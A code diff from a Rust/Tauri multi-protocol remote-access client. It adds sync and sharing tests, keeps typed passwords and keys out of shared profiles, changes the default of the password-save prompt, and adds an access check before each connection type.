+        approvals::create_schema(&c).unwrap();
+        own_profile_joins(&c, "s1", "work", &[9u8; 32], "sealed", "https://sync.example/api").unwrap();
+        assert_eq!(get_or_create_dek(&c).unwrap().0, [9u8; 32]);
+        assert_eq!(
+            (meta(&c, "share_id").as_deref(), meta(&c, "share_role").as_deref(), meta(&c, "share_name").as_deref(), meta(&c, "share_grant")),
+            (Some("s1"), Some("owner"), Some("work"), Some(grant_tag("sealed")))
+        );
+        assert!(goes_to_members(&c));
+        assert!(own_profile_joins(&c, "s2", "x", &[8u8; 32], "sealed", "https://sync.example/api").is_err());
+        assert_eq!(meta(&c, "share_id").as_deref(), Some("s1"));
+    }
+
+    // The same profile on another device is told by its rows, also ones that
+    // were deleted here since; a profile that only has the name has none of them.
+    #[test]
+    fn a_profile_is_known_by_its_rows() {
+        let (a, _ha, b, _hb) = linked_devices();
+        let there = collect_local_records(&a, &KEY, "").unwrap();
+        assert!(there.iter().all(|r| is_known_row(&b, r)));
+        b.execute("DELETE FROM credentials", []).unwrap();
+        assert!(there.iter().all(|r| is_known_row(&b, r)), "a deleted one too");
+        let (other, _) = device("C");
+        other.execute("INSERT INTO servers(name,host,port) VALUES('hop','j.example',22)", []).unwrap();
+        assert!(!there.iter().any(|r| is_known_row(&other, r)), "the same names, another profile");
+    }
+
+    // A share that was left, or whose key was replaced, has no key change due.
+    #[test]
+    fn a_due_key_change_goes_with_the_share() {
+        let (c, h) = member("O", "owner");
+        create_share_pins(&c).unwrap();
+        c.execute("INSERT INTO sync_meta(key,value) VALUES('key_replace_due','1')", []).unwrap();
+        leave_share_locally(&c, "s1", "owner", &h).unwrap();
+        assert_eq!(meta(&c, "key_replace_due"), None);
+    }
+
+    // Which servers' forwards a merge changed: their tabs read them again.
+    #[test]
+    fn the_saved_forwards_a_merge_changed_are_seen() {
+        let (a, _ha) = device("A");
+        a.execute_batch("INSERT INTO servers(name,host,port,tunnels) VALUES('x','h',22,'[]'),('y','h',22,'[]');").unwrap();
+        let (b, hb) = device("B");
+        apply_remote_records(&b, &KEY, &collect_local_records(&a, &KEY, "").unwrap(), &hb).unwrap();
+        let before = saved_rules(&b);
+        a.execute("UPDATE servers SET tunnels='[{\"type\":\"D\",\"local\":\"1080\",\"remote\":\"\"}]' WHERE name='x'", []).unwrap();
+        a.execute("UPDATE servers SET color='#fff' WHERE name='y'", []).unwrap();
+        apply_remote_records(&b, &KEY, &collect_local_records(&a, &KEY, "").unwrap(), &hb).unwrap();
+        let now = saved_rules(&b);
+        let changed: Vec<i32> = before.into_iter().filter(|(id, rules)| now.get(id) != Some(rules)).map(|(id, _)| id).collect();
+        let x: i32 = b.query_row("SELECT id FROM servers WHERE name='x'", [], |r| r.get(0)).unwrap();
+        assert_eq!(changed, vec![x]);
+    }
+
     // In a shared profile, a sync that would delete much of it at once (more
     // than 10 rows and more than a quarter of it), or any SSH key, waits for
     // this device's user; a smaller one goes through, and a personal profile
@@ -5479,15 +6211,15 @@ mod sync_engine_tests {
         let seed = collect_local_records(&a, &KEY, "").unwrap();
         let (p, hp) = device("P");
         apply_remote_records(&p, &KEY, &seed, &hp).unwrap();
-        assert_eq!(rows_to_delete(&p, &seed), 0, "a batch of rows to add or update deletes nothing");
+        assert_eq!(rows_to_delete(&p, &seed).len(), 0, "a batch of rows to add or update deletes nothing");
 
         a.execute("DELETE FROM servers WHERE name < 's4'", []).unwrap();
         a.execute("DELETE FROM ssh_keys", []).unwrap();
         let batch = collect_local_records(&a, &KEY, "").unwrap();
-        assert_eq!(rows_to_delete(&p, &batch), 5, "four servers and the key");
+        assert_eq!(rows_to_delete(&p, &batch).len(), 5, "four servers and the key");
         apply_remote_records(&p, &KEY, &batch, &hp).unwrap();
         assert_eq!((count(&p, "servers"), count(&p, "ssh_keys")), (2, 0));
-        assert_eq!(rows_to_delete(&p, &batch), 0, "once they are gone there is nothing left to delete");
+        assert_eq!(rows_to_delete(&p, &batch).len(), 0, "once they are gone there is nothing left to delete");
     }
 
     // The user's call: delete them here too, or keep them. Kept rows get
@@ -5513,9 +6245,13 @@ mod sync_engine_tests {
     #[test]
     fn a_kept_rows_stamp_sorts_after_the_deletion() {
         let del = "999999999999990:00007:peer";
-        assert_eq!(stamp_past("000000000000005:00000:me", del), "999999999999990:00008:peer");
+        // With this device's id: `peer` can issue its own next one itself.
+        assert_eq!(stamp_past("000000000000005:00000:me", del), "999999999999990:00008:me");
         assert_eq!(stamp_past("999999999999999:00000:me", del), "999999999999999:00000:me");
-        assert_eq!(stamp_past("000000000000005:00000:me", "999999999999990:99999:peer"), "000000000000005:00000:me");
+        assert_eq!(stamp_past("000000000000005:00000:me", "999999999999990:99999:peer"), "999999999999991:00000:me");
+        for not_a_stamp in ["", "x", "-000000000000001:00000:a", "~"] {
+            assert_eq!(stamp_past("000000000000005:00000:me", not_a_stamp), "000000000000005:00000:me", "{not_a_stamp}");
+        }
     }
 
     fn meta(c: &Connection, key: &str) -> Option<String> {
@@ -9087,14 +9823,33 @@ async fn add_server(
 /// into `ssh_keys` (public_key left empty — the connect path derives everything
 /// it needs from the private key via decode_secret_key, see the custom_key
 /// branch in initiate_connection) and reference it as `custom_key`.
+///
+/// In a profile shared with other people the password or key typed here isn't
+/// saved with it: the server then asks for it, as it does of them.
 #[tauri::command]
-async fn save_quick_connect_node(
-    state: tauri::State<'_, DbState>,
-    auth: QuickAuth,
-) -> Result<i64, String> {
-    let conn_guard = state.conn.lock().map_err(|_| "[STATE] LOCK_FAILED")?;
-    let conn = conn_guard.as_ref().ok_or("[STATE] DATABASE_NOT_INITIALIZED")?;
+async fn save_quick_connect_node(state: tauri::State<'_, DbState>, auth: QuickAuth) -> Result<QuickSaved, String> {
+    let saved = {
+        let conn_guard = state.conn.lock().map_err(|_| "[STATE] LOCK_FAILED")?;
+        let conn = conn_guard.as_ref().ok_or("[STATE] DATABASE_NOT_INITIALIZED")?;
+        quick_connect_row(conn, auth)?
+    };
+    if saved.is_new {
+        save_vault_internal(&state)?;
+    }
+    Ok(saved)
+}
 
+#[derive(Debug, serde::Serialize)]
+struct QuickSaved {
+    id: i64,
+    /// Saved without the password or key that was typed (a shared profile).
+    without_login: bool,
+    #[serde(skip)]
+    is_new: bool,
+}
+
+/// `save_quick_connect_node` on the vault.
+fn quick_connect_row(conn: &Connection, mut auth: QuickAuth) -> Result<QuickSaved, String> {
     // A blank username stays blank: the saved node then asks for it at
     // connect time too (issue #54), exactly like the live session does. An FTP
     // server without one logs in as anonymous.
@@ -9122,9 +9877,16 @@ async fn save_quick_connect_node(
         |r| r.get::<_, i64>(0),
     );
     match existing {
-        Ok(id) => return Ok(id),
+        Ok(id) => return Ok(QuickSaved { id, without_login: false, is_new: false }),
         Err(rusqlite::Error::QueryReturnedNoRows) => {}
         Err(e) => return Err(format!("[DATABASE] QUICK_NODE_LOOKUP_FAILED: {}", e)),
+    }
+    let typed = |secret: &Option<String>| secret.as_ref().is_some_and(|s| !s.trim().is_empty());
+    let without_login = goes_to_members(conn) && (typed(&auth.password) || typed(&auth.private_key));
+    if without_login {
+        auth.password = None;
+        auth.private_key = None;
+        auth.passphrase = None;
     }
 
     let name = if username.is_empty() {
@@ -9159,13 +9921,12 @@ async fn save_quick_connect_node(
         rusqlite::params![new_id],
     );
 
-    drop(conn_guard);
-    save_vault_internal(&state)?;
-    Ok(new_id)
+    Ok(QuickSaved { id: new_id, without_login, is_new: true })
 }
 
 #[tauri::command]
 async fn edit_server(
+    app: tauri::AppHandle,
     state: tauri::State<'_, DbState>,
     ssh_state: tauri::State<'_, SshState>,
     id: i32,
@@ -9271,13 +10032,31 @@ async fn edit_server(
     // ABSENT, so removing it is what lets the edit take effect. Session ids are
     // `session-{server_id}` (see openServer in the frontend).
     if tunnels_changed {
-        ssh_state
-            .session_tunnel_specs
-            .lock()
-            .await
-            .remove(&format!("session-{}", id));
+        forget_session_rules(&app, &ssh_state, id).await;
     }
     Ok(())
+}
+
+/// A server's saved forwards changed outside its tab (the server form, a
+/// sync): the tab's own list goes, so that the saved ones are read again, and
+/// its Ports panel, if open, is told. The next change in that panel saves the
+/// tab's whole list, and an old one would take away a forward someone added,
+/// or bring one back they removed, for everyone the profile is shared with.
+async fn forget_session_rules(app: &tauri::AppHandle, ssh: &SshState, server_id: i32) {
+    use tauri::Emitter;
+    let session = format!("session-{server_id}");
+    ssh.session_tunnel_specs.lock().await.remove(&session);
+    let _ = app.emit(&format!("tunnel-rules-{session}"), ());
+}
+
+/// The saved forwards of every server, to see which ones a merge changed.
+fn saved_rules(conn: &Connection) -> std::collections::HashMap<i32, String> {
+    let Ok(mut stmt) = conn.prepare("SELECT id, COALESCE(tunnels, '[]') FROM servers") else {
+        return Default::default();
+    };
+    stmt.query_map([], |r| Ok((r.get(0)?, r.get(1)?)))
+        .map(|rows| rows.flatten().collect())
+        .unwrap_or_default()
 }
 
 /// Append a single mirror spec to a saved server's mirrors column.
@@ -9984,7 +10763,7 @@ async fn get_servers(state: tauri::State<'_, DbState>) -> Result<Vec<serde_json:
 }
 
 /// Allow what this device held back for one server (see approvals.rs): the
-/// given items, or all of its items when `items` is empty. A monitor already
+/// given items, and only as the user saw them (`shown`). A monitor already
 /// polling that server picks up allowed commands at once (the save below tells
 /// it), and allowed forwards are no longer stopped in the server's session, so
 /// the next connect starts them (as does the Start button now). Autostart
@@ -9996,21 +10775,16 @@ async fn allow_held(
     ssh: tauri::State<'_, SshState>,
     server_id: i32,
     items: Vec<String>,
+    shown: approvals::Shown,
 ) -> Result<usize, String> {
     let allowed = {
         let guard = db_state.conn.lock().map_err(|_| "[STATE] LOCK_FAILED")?;
         let conn = guard.as_ref().ok_or("[STATE] DATABASE_NOT_INITIALIZED")?;
         let uuid = approvals::server_uuid(conn, server_id as i64).ok_or("[SYNC] NO_SUCH_SERVER")?;
-        let held = approvals::held_for(conn, &uuid);
-        let allowed: Vec<String> = if items.is_empty() {
-            held.into_iter().collect()
-        } else {
-            items.into_iter().filter(|i| held.contains(i)).collect()
-        };
+        let allowed = approvals::allow_shown(conn, &uuid, &items, &shown)?;
         if allowed.is_empty() {
             return Ok(0);
         }
-        approvals::allow(conn, &uuid, &allowed)?;
         allowed
     };
     if allowed.iter().any(|i| i.starts_with("tunnel:")) {
@@ -12696,7 +13470,7 @@ impl SecretPromptCtx<'_> {
             let slot = self.agent.lock().await;
             slot.agent.is_some() || !slot.identities.keys.is_empty()
         };
-        Some(SaveTarget { ticked: !keys, ..to })
+        Some(SaveTarget { keys_tried: keys, ..to })
     }
 
     /// One stretch of the login: `step`, unless the tab closes first or the
@@ -16304,6 +17078,8 @@ async fn initiate_connection(
         let conn_guard = db_state.conn.lock().map_err(|_| "[STATE] LOCK_FAILED")?;
         let conn = conn_guard.as_ref().ok_or("[STATE] DATABASE_NOT_INITIALIZED")?;
         
+        check_way_to(conn, server_id)?;
+
         // Pull both server-side and credential-side identity fields separately
         // and resolve in Rust. The previous COALESCE was order-of-precedence
         // magic that hid the actual rule from anyone reading the SQL — now the
@@ -17916,10 +18692,12 @@ struct SaveTarget {
     /// The open profile's generation then (DbState): nothing is saved into
     /// another profile.
     generation: u64,
-    /// Whether the tick starts on: not when this login also tried keys (an
-    /// ssh-agent's, or ~/.ssh/config's for the host), which a saved password
-    /// would be used instead of from then on.
-    ticked: bool,
+    /// This login also tried keys (an ssh-agent's, or ~/.ssh/config's for the
+    /// host), which a saved password would be used instead of from then on.
+    keys_tried: bool,
+    /// What is saved here goes to other people: the profile is shared, and
+    /// this device's changes go up (a viewer's stay on their device).
+    to_members: bool,
 }
 
 impl SaveTarget {
@@ -17928,17 +18706,27 @@ impl SaveTarget {
         use tauri::Manager;
         let db_state = app.state::<DbState>();
         let guard = db_state.conn.lock().ok()?;
-        guard.as_ref()?;
-        Some(Self { server_id, generation: db_state.generation_now(), ticked: true })
+        let to_members = goes_to_members(guard.as_ref()?);
+        Some(Self { server_id, generation: db_state.generation_now(), keys_tried: false, to_members })
+    }
+
+    /// Whether the tick starts on: only when saving the password does no more
+    /// than spare its owner typing it again. Giving it to other people is for
+    /// the user to choose.
+    fn ticked(&self) -> bool {
+        !self.keys_tried && !self.to_members
     }
 
     /// The "Save password" tick's JSON for a prompt, with a line under it when
     /// it starts off, or when the password would reach other servers too.
     fn offer(&self, app: &tauri::AppHandle) -> serde_json::Value {
         use tauri::Manager;
-        let mut offer = serde_json::json!({ "label": "Save password", "checked": self.ticked });
+        let mut offer = serde_json::json!({ "label": "Save password", "checked": self.ticked() });
         let mut notes = Vec::new();
-        if !self.ticked {
+        if self.to_members {
+            notes.push("This profile is shared: everyone in it gets a password saved here.".to_string());
+        }
+        if self.keys_tried {
             notes.push("Off because this login also tried keys (an ssh-agent's or ~/.ssh/config's): a saved password would be used instead of them.".to_string());
         }
         let db_state = app.state::<DbState>();
@@ -17952,6 +18740,12 @@ impl SaveTarget {
         }
         offer
     }
+}
+
+/// What is saved in the open profile reaches other people: it is shared, and
+/// this device's user can change it.
+fn goes_to_members(conn: &rusqlite::Connection) -> bool {
+    approvals::profile_is_shared(conn) && !approvals::is_viewer(conn)
 }
 
 /// When a server logs in with a saved login that other servers use too, the
@@ -18764,6 +19558,7 @@ async fn initiate_rdp(
     let ((name, host, port, user, node_key, protocol, jump_id, jump_name, gw_address, gw_login), password, login_key, shared_profile, card_choice) = {
         let guard = db_state.conn.lock().map_err(|_| "[STATE] LOCK_FAILED")?;
         let conn = guard.as_ref().ok_or("[STATE] DATABASE_NOT_INITIALIZED")?;
+        check_way_to(conn, server_id)?;
         let row = conn.query_row(
             "SELECT s.name, s.host, s.port,
                     CASE WHEN COALESCE(s.auth_type, 'vault') = 'vault' THEN c.username ELSE s.username END,
@@ -19377,6 +20172,7 @@ async fn rdp_builtin_open(
     let ((name, host, port, user, password, protocol, jump_id, jump_name), gateway, shared_profile, card_choice) = {
         let guard = db_state.conn.lock().map_err(|_| "[STATE] LOCK_FAILED")?;
         let conn = guard.as_ref().ok_or("[STATE] DATABASE_NOT_INITIALIZED")?;
+        check_way_to(conn, server_id)?;
         let (row, gateway) = conn.query_row(
             "SELECT s.name, s.host, s.port,
                     CASE WHEN COALESCE(s.auth_type, 'vault') = 'vault' THEN c.username ELSE s.username END,
@@ -20293,6 +21089,7 @@ async fn telnet_connect(
     let ((name, host, port, protocol, jump_id, jump_name), card_choice) = {
         let guard = db_state.conn.lock().map_err(|_| "[STATE] LOCK_FAILED")?;
         let conn = guard.as_ref().ok_or("[STATE] DATABASE_NOT_INITIALIZED")?;
+        check_way_to(conn, server_id)?;
         let row = conn.query_row(
             "SELECT s.name, s.host, s.port, s.protocol, s.jump_host_id, j.name
              FROM servers s
@@ -20557,6 +21354,7 @@ async fn ftp_connect(
     let ((name, host, port, user, password, protocol, jump_id, jump_name, proxy), card_choice) = {
         let guard = db_state.conn.lock().map_err(|_| "[STATE] LOCK_FAILED")?;
         let conn = guard.as_ref().ok_or("[STATE] DATABASE_NOT_INITIALIZED")?;
+        check_way_to(conn, server_id)?;
         let row = conn.query_row(
             "SELECT s.name, s.host, s.port,
                     CASE WHEN COALESCE(s.auth_type, 'vault') = 'vault' THEN c.username ELSE s.username END,
@@ -21013,6 +21811,7 @@ async fn serial_connect(
     let (name, host, protocol, settings) = {
         let guard = db_state.conn.lock().map_err(|_| "[STATE] LOCK_FAILED")?;
         let conn = guard.as_ref().ok_or("[STATE] DATABASE_NOT_INITIALIZED")?;
+        check_way_to(conn, server_id)?;
         conn.query_row("SELECT name, host, protocol, serial FROM servers WHERE id = ?1", [server_id], |r| {
             Ok((
                 r.get::<_, Option<String>>(0)?.unwrap_or_default(),
@@ -21147,6 +21946,7 @@ async fn vnc_open(
     let ((name, host, port, password, protocol, jump_id, jump_name), card_choice) = {
         let guard = db_state.conn.lock().map_err(|_| "[STATE] LOCK_FAILED")?;
         let conn = guard.as_ref().ok_or("[STATE] DATABASE_NOT_INITIALIZED")?;
+        check_way_to(conn, server_id)?;
         let row = conn.query_row(
             "SELECT s.name, s.host, s.port,
                     CASE WHEN COALESCE(s.auth_type, 'vault') = 'vault' THEN c.password ELSE s.password END,
@@ -29114,6 +29914,7 @@ fn resolve_node_auth_for_monitor(
     conn: &rusqlite::Connection,
     node_id: i32,
 ) -> Result<monitor::NodeAuth, String> {
+    check_way_to(conn, node_id)?;
     let mut stmt = conn.prepare("
         SELECT s.host, s.port,
                s.username, c.username,
@@ -29970,7 +30771,7 @@ pub fn run() {
             cloud_config::cloud_get_config, cloud_config::cloud_set_config, cloud_config::cloud_test_connection,
             sync_now, move_profile_to_current_server,
             identity_status, setup_identity, reset_identity,
-            share_current_profile, invite_to_share, list_shares, share_member_list,
+            share_current_profile, shared_elsewhere, join_own_share, invite_to_share, list_shares, share_member_list,
             accept_share, import_shared_profile, restore_personal_profile, share_set_role, share_revoke, share_leave, share_delete,
             profile_share_status, stop_sharing, profile_sync_stats, share_key_state, accept_share_key, share_replace_key, held_deletions_list, resolve_held_deletions, cloud_resume_profile, profile_copies, restore_profile_copy, folder_copy_status, folder_copy_choose, folder_copy_stop, folder_copy_now,
             set_editor_label,
